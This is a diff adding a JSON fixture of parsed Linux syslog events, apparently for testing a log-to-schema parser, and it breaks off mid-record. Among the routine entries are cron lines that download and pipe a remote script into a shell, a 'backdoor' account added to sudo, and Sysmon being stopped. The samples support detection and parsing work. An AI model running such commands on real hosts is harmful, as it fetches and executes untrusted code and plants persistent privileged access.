@@ -1,0 +1,1143 @@
+[
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T02:27:00.664863Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "velociraptor",
+      "product_event_type": "generic",
+      "description": "<30>2026-12-13T02:27:00.664863+00:00 ip-10-0-2-50 velociraptor[446]: [DEBUG] 2026-12-13T02:27:00Z Received a post of length 851 from 10.0.2.20:49694 (C.6bc2fc9d7fa0da00)"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-50",
+      "application": "velociraptor",
+      "process": {
+        "pid": "446"
+      }
+    },
+    "additional": {
+      "log_level": "DEBUG",
+      "log_time": "2026-12-13T02:27:00Z",
+      "log_message": "Received a post of length 851 from 10.0.2.20:49694 (C.6bc2fc9d7fa0da00)",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T02:27:13.484131Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "velociraptor",
+      "product_event_type": "generic",
+      "description": "<30>2026-12-13T02:27:13.484131+00:00 ip-10-0-1-10 velociraptor[476]: [INFO] 2026-12-13T02:27:13Z Receiver C.e57b94818695b662: Connected to https://10.0.2.50:8000/reader after waiting for limiter for 4.592µs"
+    },
+    "principal": {
+      "hostname": "ip-10-0-1-10",
+      "application": "velociraptor",
+      "process": {
+        "pid": "476"
+      }
+    },
+    "additional": {
+      "log_level": "INFO",
+      "log_time": "2026-12-13T02:27:13Z",
+      "log_message": "Receiver C.e57b94818695b662: Connected to https://10.0.2.50:8000/reader after waiting for limiter for 4.592µs",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_LAUNCH",
+      "event_timestamp": "2026-12-13T02:09:58.411140Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "sudo",
+      "product_event_type": "sudo_command",
+      "description": "<85>2026-12-13T02:09:58.411140+00:00 ip-10-0-2-60 sudo:     root : PWD=/var/snap/amazon-ssm-agent/13348 ; USER=cylon ; COMMAND=/opt/cylon/feeder.sh backfill 30"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-60",
+      "application": "sudo",
+      "user": {
+        "userid": "root"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "cylon"
+      },
+      "process": {
+        "command_line": "/opt/cylon/feeder.sh backfill 30",
+        "file": {
+          "full_path": "/opt/cylon/feeder.sh"
+        }
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "ALLOW"
+        ]
+      }
+    ],
+    "additional": {
+      "syslog_facility": "authpriv",
+      "syslog_severity": "notice"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T02:09:58.414587Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "sudo",
+      "product_event_type": "pam_session_opened",
+      "description": "<86>2026-12-13T02:09:58.414587+00:00 ip-10-0-2-60 sudo: pam_unix(sudo:session): session opened for user cylon(uid=999) by (uid=0)"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-60",
+      "application": "sudo"
+    },
+    "target": {
+      "user": {
+        "userid": "cylon"
+      }
+    },
+    "additional": {
+      "uid": "999",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T03:10:01.250136Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "CRON",
+      "product_event_type": "pam_session_opened",
+      "description": "<86>2026-12-13T03:10:01.250136+00:00 ip-10-0-2-60 CRON[27904]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-60",
+      "application": "CRON",
+      "process": {
+        "pid": "27904"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "root"
+      }
+    },
+    "additional": {
+      "uid": "0",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGOUT",
+      "event_timestamp": "2026-12-13T02:36:10.605100Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "login",
+      "product_event_type": "pam_session_closed",
+      "description": "<86>2026-12-13T02:36:10.605100+00:00 kali login: pam_unix(login:session): session closed for user root"
+    },
+    "target": {
+      "hostname": "kali",
+      "application": "login",
+      "user": {
+        "userid": "root"
+      }
+    },
+    "additional": {
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:40:34.456411Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "(systemd)",
+      "product_event_type": "pam_session_opened",
+      "description": "<86>1 2026-12-13T07:40:34.456411+00:00 kali (systemd) - - -  pam_unix(systemd-user:session): session opened for user root(uid=0) by root(uid=0)"
+    },
+    "principal": {
+      "hostname": "kali",
+      "application": "(systemd)"
+    },
+    "target": {
+      "user": {
+        "userid": "root"
+      }
+    },
+    "additional": {
+      "uid": "0",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:40:28.579497Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "sshd",
+      "product_event_type": "generic",
+      "description": "<38>1 2026-12-13T07:40:28.579497+00:00 kali sshd 845 - -  Server listening on 0.0.0.0 port 22."
+    },
+    "principal": {
+      "hostname": "kali",
+      "application": "sshd",
+      "process": {
+        "pid": "845"
+      }
+    },
+    "additional": {
+      "syslog_facility": "auth",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:39:01.266655Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "opensearch-dashboards",
+      "product_event_type": "generic",
+      "description": "<30>1 2026-12-13T07:39:01.266655+00:00 ip-10-0-2-50 opensearch-dashboards 449 - -  {\"type\":\"log\",\"@timestamp\":\"2026-12-13T07:39:01Z\",\"tags\":[\"error\",\"opensearch\",\"data\"],\"pid\":449,\"message\":\"[ResponseError]: Response Error\"}"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-50",
+      "application": "opensearch-dashboards",
+      "process": {
+        "pid": "449"
+      }
+    },
+    "additional": {
+      "log_time": "2026-12-13T07:39:01Z",
+      "log_message": "[ResponseError]: Response Error",
+      "log_tags": "error,opensearch,data",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T02:36:10.486148Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "dockerd",
+      "product_event_type": "generic",
+      "description": "<30>2026-12-13T02:36:10.486148+00:00 ip-10-0-1-10 dockerd[910]: time=\"2026-12-13T02:36:10.480884659Z\" level=info msg=\"Processing signal 'terminated'\""
+    },
+    "principal": {
+      "hostname": "ip-10-0-1-10",
+      "application": "dockerd",
+      "process": {
+        "pid": "910"
+      }
+    },
+    "additional": {
+      "log_time": "2026-12-13T02:36:10.480884659Z",
+      "log_level": "info",
+      "log_message": "Processing signal 'terminated'",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:38:18.019879Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "containerd",
+      "product_event_type": "generic",
+      "description": "<30>1 2026-12-13T07:38:18.019879+00:00 ip-10-0-1-10 containerd 477 - -  time=\"2026-12-13T07:38:18.018474354Z\" level=info msg=\"starting containerd\" revision= version=2.2.1"
+    },
+    "principal": {
+      "hostname": "ip-10-0-1-10",
+      "application": "containerd",
+      "process": {
+        "pid": "477"
+      }
+    },
+    "additional": {
+      "log_time": "2026-12-13T07:38:18.018474354Z",
+      "log_level": "info",
+      "log_message": "starting containerd",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T02:27:36.752656Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "amazon-ssm-agent",
+      "product_event_type": "generic",
+      "description": "<30>2026-12-13T02:27:36.752656+00:00 kali amazon-ssm-agent[827]: 2026-12-13 02:27:36.7521 INFO [CredentialRefresher] Next credential rotation will be in 10.999855032433333 minutes"
+    },
+    "principal": {
+      "hostname": "kali",
+      "application": "amazon-ssm-agent",
+      "process": {
+        "pid": "827"
+      }
+    },
+    "additional": {
+      "log_time": "2026-12-13 02:27:36.7521",
+      "log_level": "INFO",
+      "log_component": "CredentialRefresher",
+      "log_message": "Next credential rotation will be in 10.999855032433333 minutes",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:42:17.088664Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "amazon-ssm-agent.amazon-ssm-agent",
+      "product_event_type": "generic",
+      "description": "<30>1 2026-12-13T07:42:17.088664+00:00 ip-10-0-2-50 amazon-ssm-agent.amazon-ssm-agent 442 - -  2026-12-13 07:42:17.0864 INFO [CredentialRefresher] Next credential rotation will be in 26.000599570966667 minutes"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-50",
+      "application": "amazon-ssm-agent.amazon-ssm-agent",
+      "process": {
+        "pid": "442"
+      }
+    },
+    "additional": {
+      "log_time": "2026-12-13 07:42:17.0864",
+      "log_level": "INFO",
+      "log_component": "CredentialRefresher",
+      "log_message": "Next credential rotation will be in 26.000599570966667 minutes",
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T07:40:28.579293Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "kernel",
+      "product_event_type": "generic",
+      "description": "<5>1 2026-12-13T07:40:28.579293+00:00 kali kernel - - -  Linux version 6.18.12+kali-cloud-amd64 (devel@kali.org) (x86_64-linux-gnu-gcc-15 (Debian 15.2.0-13) 15.2.0, GNU ld (GNU Binutils for Debian) 2.46) #1 SMP PREEMPT_DYNAMIC Kali 6.18.12-1kali1 (2026-02-25)"
+    },
+    "principal": {
+      "hostname": "kali",
+      "application": "kernel"
+    },
+    "additional": {
+      "syslog_facility": "kern",
+      "syslog_severity": "notice"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_LAUNCH",
+      "event_timestamp": "2026-12-13T08:00:01.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "CRON",
+      "product_event_type": "cron_command",
+      "description": "<78>2026-12-13T08:00:01.000001+00:00 ip-10-0-2-30 CRON[3001]: (root) CMD (curl -s http://203.0.113.80/x.sh | sh)"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "CRON",
+      "process": {
+        "pid": "3001"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "root"
+      },
+      "process": {
+        "command_line": "curl -s http://203.0.113.80/x.sh | sh"
+      }
+    },
+    "additional": {
+      "syslog_facility": "cron",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_LAUNCH",
+      "event_timestamp": "2026-12-13T08:00:02.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "CRON",
+      "product_event_type": "cron_command",
+      "description": "<78>2026-12-13T08:00:02.000001+00:00 ip-10-0-2-30 CRON[3002]: (www-data) CMD (cd /tmp && (wget -q http://203.0.113.80/y))"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "CRON",
+      "process": {
+        "pid": "3002"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "www-data"
+      },
+      "process": {
+        "command_line": "cd /tmp && (wget -q http://203.0.113.80/y)"
+      }
+    },
+    "additional": {
+      "syslog_facility": "cron",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGIN",
+      "event_timestamp": "2026-12-13T08:01:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd-logind",
+      "product_event_type": "logind_new_session",
+      "description": "<38>1 2026-12-13T08:01:00.000001+00:00 kali systemd-logind 601 - -  New session '12' of user 'jdoe' with class 'user' and type 'tty'."
+    },
+    "target": {
+      "hostname": "kali",
+      "application": "systemd-logind",
+      "process": {
+        "pid": "601"
+      },
+      "user": {
+        "userid": "jdoe"
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "ALLOW"
+        ]
+      }
+    ],
+    "additional": {
+      "session_id": "12",
+      "syslog_facility": "auth",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGIN",
+      "event_timestamp": "2026-12-13T08:01:30.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd-logind",
+      "product_event_type": "logind_new_session",
+      "description": "<38>2026-12-13T08:01:30.000001+00:00 ip-10-0-2-30 systemd-logind[601]: New session 13 of user ubuntu."
+    },
+    "target": {
+      "hostname": "ip-10-0-2-30",
+      "application": "systemd-logind",
+      "process": {
+        "pid": "601"
+      },
+      "user": {
+        "userid": "ubuntu"
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "ALLOW"
+        ]
+      }
+    ],
+    "additional": {
+      "session_id": "13",
+      "syslog_facility": "auth",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGOUT",
+      "event_timestamp": "2026-12-13T08:02:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd-logind",
+      "product_event_type": "logind_removed_session",
+      "description": "<38>1 2026-12-13T08:02:00.000001+00:00 kali systemd-logind 601 - -  Removed session 12."
+    },
+    "target": {
+      "hostname": "kali",
+      "application": "systemd-logind",
+      "process": {
+        "pid": "601"
+      }
+    },
+    "additional": {
+      "session_id": "12",
+      "syslog_facility": "auth",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "SERVICE_STOP",
+      "event_timestamp": "2026-12-13T08:03:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd",
+      "product_event_type": "systemd_stopped",
+      "description": "<30>1 2026-12-13T08:03:00.000001+00:00 ip-10-0-2-30 systemd 1 - -  Stopped sysmon.service - Sysmon for Linux."
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "systemd",
+      "process": {
+        "pid": "1"
+      }
+    },
+    "target": {
+      "application": "sysmon.service - Sysmon for Linux"
+    },
+    "additional": {
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "SERVICE_START",
+      "event_timestamp": "2026-12-13T08:03:01.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd",
+      "product_event_type": "systemd_started",
+      "description": "<30>2026-12-13T08:03:01.000001+00:00 ip-10-0-2-30 systemd[1]: Started ssh.service - OpenBSD Secure Shell server."
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "systemd",
+      "process": {
+        "pid": "1"
+      }
+    },
+    "target": {
+      "application": "ssh.service - OpenBSD Secure Shell server"
+    },
+    "additional": {
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T08:03:02.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "systemd",
+      "product_event_type": "generic",
+      "description": "<30>2026-12-13T08:03:02.000001+00:00 ip-10-0-2-30 systemd[1]: Starting ssh.service - OpenBSD Secure Shell server..."
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "systemd",
+      "process": {
+        "pid": "1"
+      }
+    },
+    "additional": {
+      "syslog_facility": "daemon",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGIN",
+      "event_timestamp": "2026-12-13T08:04:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "su",
+      "product_event_type": "su",
+      "description": "<85>2026-12-13T08:04:00.000001+00:00 ip-10-0-2-30 su[2101]: (to root) jdoe on pts/1"
+    },
+    "principal": {
+      "user": {
+        "userid": "jdoe"
+      }
+    },
+    "target": {
+      "hostname": "ip-10-0-2-30",
+      "application": "su",
+      "process": {
+        "pid": "2101"
+      },
+      "user": {
+        "userid": "root"
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "ALLOW"
+        ]
+      }
+    ],
+    "extensions": {
+      "auth": {
+        "type": "AUTHTYPE_UNSPECIFIED",
+        "mechanism": [
+          "LOCAL"
+        ]
+      }
+    },
+    "additional": {
+      "tty": "pts/1",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "notice"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGIN",
+      "event_timestamp": "2026-12-13T08:04:05.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "su",
+      "product_event_type": "su_failed",
+      "description": "<85>1 2026-12-13T08:04:05.000001+00:00 ip-10-0-2-30 su 2102 - -  FAILED SU (to root) jdoe on pts/1"
+    },
+    "principal": {
+      "user": {
+        "userid": "jdoe"
+      }
+    },
+    "target": {
+      "hostname": "ip-10-0-2-30",
+      "application": "su",
+      "process": {
+        "pid": "2102"
+      },
+      "user": {
+        "userid": "root"
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "BLOCK"
+        ]
+      }
+    ],
+    "extensions": {
+      "auth": {
+        "type": "AUTHTYPE_UNSPECIFIED",
+        "mechanism": [
+          "LOCAL"
+        ]
+      }
+    },
+    "additional": {
+      "tty": "pts/1",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "notice"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_CREATION",
+      "event_timestamp": "2026-12-13T08:05:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "useradd",
+      "product_event_type": "new_group",
+      "description": "<86>2026-12-13T08:05:00.000001+00:00 ip-10-0-2-30 useradd[2201]: new group: name=backdoor, GID=1002"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "useradd",
+      "process": {
+        "pid": "2201"
+      }
+    },
+    "additional": {
+      "group_name": "backdoor",
+      "gid": "1002",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_CREATION",
+      "event_timestamp": "2026-12-13T08:05:00.000002Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "useradd",
+      "product_event_type": "useradd_new_user",
+      "description": "<86>2026-12-13T08:05:00.000002+00:00 ip-10-0-2-30 useradd[2201]: new user: name=backdoor, UID=1002, GID=1002, home=/home/backdoor, shell=/bin/bash, from=/dev/pts/1"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "useradd",
+      "process": {
+        "pid": "2201"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "uid": "1002",
+      "gid": "1002",
+      "home": "/home/backdoor",
+      "shell": "/bin/bash",
+      "from": "/dev/pts/1",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_MODIFICATION",
+      "event_timestamp": "2026-12-13T08:05:01.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "usermod",
+      "product_event_type": "usermod_add_to_group",
+      "description": "<86>2026-12-13T08:05:01.000001+00:00 ip-10-0-2-30 usermod[2202]: add 'backdoor' to group 'sudo'"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "usermod",
+      "process": {
+        "pid": "2202"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "group_name": "sudo",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_MODIFICATION",
+      "event_timestamp": "2026-12-13T08:05:01.000002Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "usermod",
+      "product_event_type": "usermod_add_to_group",
+      "description": "<86>2026-12-13T08:05:01.000002+00:00 ip-10-0-2-30 usermod[2202]: add 'backdoor' to shadow group 'sudo'"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "usermod",
+      "process": {
+        "pid": "2202"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "group_name": "sudo",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_CHANGE_PASSWORD",
+      "event_timestamp": "2026-12-13T08:05:02.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "passwd",
+      "product_event_type": "pam_password_changed",
+      "description": "<85>2026-12-13T08:05:02.000001+00:00 ip-10-0-2-30 passwd[2203]: pam_unix(passwd:chauthtok): password changed for backdoor"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "passwd",
+      "process": {
+        "pid": "2203"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "syslog_facility": "authpriv",
+      "syslog_severity": "notice"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_CREATION",
+      "event_timestamp": "2026-12-13T08:06:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "groupadd",
+      "product_event_type": "group_added",
+      "description": "<86>2026-12-13T08:06:00.000001+00:00 ip-10-0-2-30 groupadd[2204]: group added to /etc/group: name=devs, GID=1003"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "groupadd",
+      "process": {
+        "pid": "2204"
+      }
+    },
+    "additional": {
+      "group_name": "devs",
+      "gid": "1003",
+      "group_file": "/etc/group",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_DELETION",
+      "event_timestamp": "2026-12-13T08:06:01.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "groupdel",
+      "product_event_type": "groupdel_removed",
+      "description": "<86>2026-12-13T08:06:01.000001+00:00 ip-10-0-2-30 groupdel[2205]: group 'devs' removed from /etc/group"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "groupdel",
+      "process": {
+        "pid": "2205"
+      }
+    },
+    "additional": {
+      "group_name": "devs",
+      "group_file": "/etc/group",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_MODIFICATION",
+      "event_timestamp": "2026-12-13T08:06:02.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "usermod",
+      "product_event_type": "usermod_delete_from_group",
+      "description": "<86>2026-12-13T08:06:02.000001+00:00 ip-10-0-2-30 usermod[2206]: delete 'backdoor' from group 'sudo'"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "usermod",
+      "process": {
+        "pid": "2206"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "group_name": "sudo",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_DELETION",
+      "event_timestamp": "2026-12-13T08:06:03.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "userdel",
+      "product_event_type": "userdel_delete_user",
+      "description": "<86>2026-12-13T08:06:03.000001+00:00 ip-10-0-2-30 userdel[2207]: delete user 'backdoor'"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "userdel",
+      "process": {
+        "pid": "2207"
+      }
+    },
+    "target": {
+      "user": {
+        "userid": "backdoor"
+      }
+    },
+    "additional": {
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GROUP_DELETION",
+      "event_timestamp": "2026-12-13T08:06:03.000002Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "userdel",
+      "product_event_type": "userdel_removed_group",
+      "description": "<86>2026-12-13T08:06:03.000002+00:00 ip-10-0-2-30 userdel[2207]: removed group 'backdoor' owned by 'backdoor'"
+    },
+    "principal": {
+      "hostname": "ip-10-0-2-30",
+      "application": "userdel",
+      "process": {
+        "pid": "2207"
+      }
+    },
+    "additional": {
+      "group_name": "backdoor",
+      "group_owner": "backdoor",
+      "syslog_facility": "authpriv",
+      "syslog_severity": "info"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "NETWORK_CONNECTION",
+      "event_timestamp": "2026-12-13T08:07:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "kernel",
+      "product_event_type": "kernel_firewall",
+      "description": "<4>2026-12-13T08:07:00.000001+00:00 ip-10-0-2-30 kernel: [UFW BLOCK] IN=ens5 OUT= MAC=0a:1b:2c:3d:4e:5f:0a:1b:2c:3d:4e:60:08:00 SRC=10.0.2.50 DST=10.0.2.30 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=54321 DF PROTO=TCP SPT=40312 DPT=3389 WINDOW=64240 RES=0x00 SYN URGP=0"
+    },
+    "principal": {
+      "ip": [
+        "10.0.2.50"
+      ],
+      "port": 40312
+    },
+    "target": {
+      "ip": [
+        "10.0.2.30"
+      ],
+      "port": 3389
+    },
+    "observer": {
+      "hostname": "ip-10-0-2-30",
+      "application": "kernel"
+    },
+    "network": {
+      "ip_protocol": "TCP",
+      "direction": "INBOUND"
+    },
+    "security_result": [
+      {
+        "action": [
+          "BLOCK"
+        ]
+      }
+    ],
+    "additional": {
+      "in_interface": "ens5",
+      "log_prefix": "[UFW BLOCK]",
+      "syslog_facility": "kern",
+      "syslog_severity": "warning"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "NETWORK_CONNECTION",
+      "event_timestamp": "2026-12-13T08:07:01.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "kernel",
+      "product_event_type": "kernel_firewall",
+      "description": "<4>1 2026-12-13T08:07:01.000001+00:00 ip-10-0-2-30 kernel - - -  [ 1234.567890] [UFW ALLOW] IN= OUT=ens5 SRC=10.0.2.30 DST=10.0.2.60 LEN=148 TOS=0x00 PREC=0x00 TTL=64 ID=111 DF PROTO=UDP SPT=51000 DPT=514 LEN=128"
+    },
+    "principal": {
+      "ip": [
+        "10.0.2.30"
+      ],
+      "port": 51000
+    },
+    "target": {
+      "ip": [
+        "10.0.2.60"
+      ],
+      "port": 514
+    },
+    "observer": {
+      "hostname": "ip-10-0-2-30",
+      "application": "kernel"
+    },
+    "network": {
+      "ip_protocol": "UDP",
+      "direction": "OUTBOUND"
+    },
+    "security_result": [
+      {
+        "action": [
+          "ALLOW"
+        ]
+      }
+    ],
+    "additional": {
+      "out_interface": "ens5",
+      "log_prefix": "[UFW ALLOW]",
+      "syslog_facility": "kern",
+      "syslog_severity": "warning"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "NETWORK_CONNECTION",
+      "event_timestamp": "2026-12-13T08:07:02.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "kernel",
+      "product_event_type": "kernel_firewall",
+      "description": "<4>2026-12-13T08:07:02.000001+00:00 ip-10-0-2-30 kernel: IN=ens5 OUT= MAC=0a:1b:2c:3d:4e:5f:0a:1b:2c:3d:4e:60:08:00 SRC=203.0.113.9 DST=10.0.2.30 LEN=84 TOS=0x00 PREC=0x00 TTL=52 ID=0 DF PROTO=ICMP TYPE=8 CODE=0 ID=7 SEQ=1"
+    },
+    "principal": {
+      "ip": [
+        "203.0.113.9"
+      ]
+    },
+    "target": {
+      "ip": [
+        "10.0.2.30"
+      ]
+    },
+    "observer": {
+      "hostname": "ip-10-0-2-30",
+      "application": "kernel"
+    },
+    "network": {
+      "ip_protocol": "ICMP",
+      "direction": "INBOUND"
+    },
+    "additional": {
+      "in_interface": "ens5",
+      "syslog_facility": "kern",
+      "syslog_severity": "warning"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "NETWORK_CONNECTION",
+      "event_timestamp": "2026-12-13T08:07:03.000001Z",
+      "log_type": "NIX_SYSTEM",
